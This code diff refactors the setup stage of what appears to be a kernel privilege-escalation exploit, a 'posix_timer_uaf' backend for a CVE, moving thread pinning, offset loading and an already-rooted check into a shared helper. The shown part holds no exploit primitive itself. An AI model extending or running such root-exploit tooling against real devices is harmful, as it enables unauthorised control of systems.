@@ -9,6 +9,8 @@
 
 #include "session/backend/cve_2026_98260_backend.hpp"
 
+#include "session/backend/backend_steps.hpp"
+
 #include "session/backend/retry_stage.hpp"
 
 #include "attack/ops.hpp"
@@ -247,31 +249,10 @@ namespace lsprivilege::session::backend {
                                                const profile::kernel_offsets &decoded,
                                                const char *debug_dir,
                                                bool force_attack) {
-        support::disable_rseq_for_thread();
-        kernel::set_unbuffer();
-        signal(SIGPIPE, SIG_IGN);
-        kernel::set_limit();
-        route::reserve_standard_io();
-        if (config::runtime_config_snapshot().init() != 0) {
-            pr_error("runtime configuration failed errno=%d\n", errno);
-            throw FatalError{};
-        }
-        if (debug_dir && debug_dir[0])
-            config::runtime_config_snapshot().debug_dir = debug_dir;
-        if (!session.profile.loaded())
-            attack::install_profile(decoded);
-        if (!force_attack && ksu_root_owned()) {
-            pr_warning("%s already has root; skipping exploit\n",
-                       config::runtime_config_snapshot().manager_name());
-            return StageResult::Done;
-        }
-        attack::apply_iomem_cache();
-        support::log_startup_context();
-        support::init_p0_profile();
-        kernel::pin_to_core(static_cast<size_t>(config::runtime_config_snapshot().main_cpu));
-        pr_info("main thread running on cpu=%d\n", sched_getcpu());
-        attack::timer_reset();
-        attack::timer_mark("exploit start");
+        const StageResult common = run_common_setup(
+            session, decoded, debug_dir, force_attack,
+            CommonSetupOptions{.init_heap = false, .write_root_script = false});
+        if (common != StageResult::Continue) return common;
         if (!route::posix_timer_geometry_valid(session.profile)) {
             pr_error("posix_timer_uaf geometry is incomplete\n");
             throw FatalError{};
